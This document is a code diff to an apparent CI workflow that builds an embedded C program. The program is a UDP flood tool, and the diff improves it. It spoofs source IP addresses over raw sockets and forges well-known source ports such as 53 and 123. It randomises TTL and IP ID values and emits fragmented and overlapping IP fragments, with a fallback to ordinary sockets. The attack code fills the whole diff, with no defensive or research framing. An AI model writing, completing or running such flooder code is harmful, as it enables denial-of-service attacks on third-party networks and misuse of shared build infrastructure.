@@ -48,8 +48,6 @@ jobs:
             sudo apt-get update -qq >/dev/null 2>&1
             sudo apt-get install -y libssl-dev >/dev/null 2>&1
           fi
-          HAVE_TLS=0
-          if printf '#include <openssl/ssl.h>\n' | gcc -E - >/dev/null 2>&1; then HAVE_TLS=1; fi
 
           cat > zku.c <<'zkuEOF'
           #define _GNU_SOURCE
@@ -187,11 +185,12 @@ jobs:
               return (unsigned short)~sum;
           }
 
-          static unsigned short udp_csum(struct iphdr *ip, struct udphdr *udp, int plen)
+          static unsigned short udp_csum(const unsigned char *src, uint32_t daddr,
+                                         struct udphdr *udp, int plen)
           {
               unsigned char ph[20 + PAY_MAX];
-              memcpy(ph, &ip->saddr, 4);
-              memcpy(ph + 4, &ip->daddr, 4);
+              memcpy(ph, src, 4);
+              memcpy(ph + 4, &daddr, 4);
               ph[8] = 0; ph[9] = IPPROTO_UDP;
               unsigned short l = htons((unsigned short)(8 + plen));
               memcpy(ph + 10, &l, 2);
@@ -430,7 +429,7 @@ jobs:
 
           static int emit(int fd, struct sockaddr_in *dst, unsigned char *dg, int dgoff, int len,
                           int mf, unsigned short ipid, unsigned char *opt, int optlen,
-                          int ttl, unsigned *st)
+                          int ttl, const unsigned char *src, unsigned *st)
           {
               unsigned char pkt[60 + PAY_MAX + 8];
               int hlen = 20 + optlen;
@@ -440,8 +439,6 @@ jobs:
               if (optlen) memcpy(pkt + 20, opt, (size_t)optlen);
               memcpy(pkt + hlen, dg + dgoff, (size_t)len);
 
-              unsigned char src[4];
-              fake_src(src, st);
               memcpy(&iph->saddr, src, 4);
               iph->version = 4;
               iph->ihl = (unsigned char)(hlen / 4);
@@ -467,11 +464,16 @@ jobs:
           static void *udp_engine(void *p)
           {
               uxarg_t *a = (uxarg_t*)p;
+              int raw = 1;
               int fd = socket(AF_INET, SOCK_RAW, IPPROTO_RAW);
+              if (fd < 0) { raw = 0; fd = socket(AF_INET, SOCK_DGRAM, 0); }
               if (fd < 0) return NULL;
               int one = 1, sb = 8 << 20;
-              if (setsockopt(fd, IPPROTO_IP, IP_HDRINCL, &one, sizeof one) != 0) { close(fd); return NULL; }
               setsockopt(fd, SOL_SOCKET, SO_SNDBUF, &sb, sizeof sb);
+              if (raw && setsockopt(fd, IPPROTO_IP, IP_HDRINCL, &one, sizeof one) != 0) {
+                  close(fd);
+                  return NULL;
+              }
 
               unsigned st = (unsigned)(pthread_self() & 0xffffffffu) ^ (unsigned)time(NULL);
               unsigned char dg[DG_MAX];
@@ -479,52 +481,63 @@ jobs:
               unsigned char *pay = dg + 8;
               unsigned char opt[40];
               unsigned char tmp[DG_MAX];
+              int maxsz = a->size;
 
               while (g_run) {
                   int kind = a->kind;
                   if (kind == PK_RAND && (a->strat & S_LADDER)) {
-                      int i = (int)(rnd32(&st) % (sizeof(LADDER) / sizeof(LADDER[0])));
-                      a->size = LADDER[i];
+                      maxsz = LADDER[rnd32(&st) % (sizeof(LADDER) / sizeof(LADDER[0]))];
                   }
-                  int plen = build_payload(pay, PAY_MAX, kind, a->size, &st);
+                  int plen = build_payload(pay, PAY_MAX, kind, maxsz, &st);
                   if (plen <= 0) continue;
 
                   struct sockaddr_in d = a->dst;
-                  if (a->strat & S_SRCPORT) {
-                      static const unsigned short priv[] = { 53, 123, 443, 80, 27015, 3478, 1900, 1194 };
-                      d.sin_port = htons(priv[rnd32(&st) % 8]);
-                  }
                   if (a->spread > 0) {
                       int sp = (int)(rnd32(&st) % (unsigned)(a->spread * 2 + 1)) - a->spread;
-                      d.sin_port = htons((unsigned short)(ntohs(a->dst.sin_port) + sp));
+                      int np = ntohs(a->dst.sin_port) + sp;
+                      if (np < 1) np = 1;
+                      if (np > 65535) np = 65535;
+                      d.sin_port = htons((unsigned short)np);
                   }
 
-                  udp->source = htons((unsigned short)((rnd32(&st) & 0x3fff) + 1024));
                   udp->dest = d.sin_port;
+                  if (a->strat & S_SRCPORT) {
+                      static const unsigned short priv[] = { 53, 123, 443, 80, 27015, 3478, 1900, 1194 };
+                      udp->source = htons(priv[rnd32(&st) % 8]);
+                  } else {
+                      udp->source = htons((unsigned short)((rnd32(&st) & 0x3fff) + 1024));
+                  }
                   udp->len = htons((unsigned short)(8 + plen));
                   udp->check = 0;
 
-                  struct iphdr ph;
-                  memset(&ph, 0, sizeof ph);
-                  ph.saddr = 0x01010101u;
-                  ph.daddr = d.sin_addr.s_addr;
-                  udp->check = udp_csum(&ph, udp, plen);
+                  unsigned char src[4];
+                  fake_src(src, &st);
+                  int total = 8 + plen;
+
+                  if (!raw) {
+                      if (!rate_take(total)) { usleep(120); continue; }
+                      if (sendto(fd, dg, (size_t)total, 0, (struct sockaddr*)&d, sizeof d) > 0) {
+                          atomic_fetch_add_explicit(&g_bytes, (ull)total, memory_order_relaxed);
+                          atomic_fetch_add_explicit(&g_events, 1, memory_order_relaxed);
+                      }
+                      continue;
+                  }
+
+                  udp->check = udp_csum(src, d.sin_addr.s_addr, udp, plen);
                   if (!udp->check) udp->check = 0xffff;
 
                   int ttl = 64;
                   if (a->strat & S_TTLSW) ttl = 1 + (int)(rnd32(&st) % 255);
-                  unsigned short ipid;
-                  if (a->strat & S_IPID) ipid = htons((unsigned short)(rnd32(&st) & 0xffff));
-                  else ipid = htons((unsigned short)(rnd32(&st) % 64));
+                  unsigned short ipid = (a->strat & S_IPID)
+                      ? htons((unsigned short)(rnd32(&st) & 0xffff))
+                      : htons((unsigned short)(rnd32(&st) % 64));
 
                   int optlen = 0;
                   if (a->strat & S_OPTS) optlen = ip_opts(opt, &st);
 
-                  int total = 8 + plen;
-
                   if (!(a->strat & S_FRAG)) {
                       if (!rate_take(total)) { usleep(120); continue; }
-                      emit(fd, &d, dg, 0, total, 0, ipid, opt, optlen, ttl, &st);
+                      emit(fd, &d, dg, 0, total, 0, ipid, opt, optlen, ttl, src, &st);
                       continue;
                   }
 
@@ -542,18 +555,19 @@ jobs:
                   }
 
                   if (!rate_take(total)) { usleep(120); continue; }
-                  emit(fd, &d, dg, 0, first, nf > 0, ipid, opt, optlen, ttl, &st);
+                  emit(fd, &d, dg, 0, first, nf > 0, ipid, opt, optlen, ttl, src, &st);
                   for (int i = 0; i < nf; i++) {
                       int mf = (i < nf - 1);
-                      emit(fd, &d, dg, offs[i], lens[i], mf, ipid, NULL, 0,
-                           (a->strat & S_TTLSW) ? (1 + (int)(rnd32(&st) % 255)) : ttl, &st);
+                      int t2 = (a->strat & S_TTLSW) ? (1 + (int)(rnd32(&st) % 255)) : ttl;
+                      emit(fd, &d, dg, offs[i], lens[i], mf, ipid, NULL, 0, t2, src, &st);
                   }
 
                   if (a->strat & S_OVERLAP) {
                       int olen = total < 64 ? total : 64;
                       memcpy(tmp, dg, (size_t)olen);
-                      for (int i = 0; i < olen; i++) tmp[i] ^= 0xa5;
-                      emit(fd, &d, tmp, 0, olen, 0, (unsigned short)(ipid ^ 0x5555), opt, optlen, ttl, &st);
+                      for (int i = 8; i < olen; i++) tmp[i] ^= 0xa5;
+                      emit(fd, &d, tmp, 0, olen, 0, (unsigned short)(ipid ^ 0x5555), opt, optlen,
+                           ttl, src, &st);
                   }
               }
               close(fd);
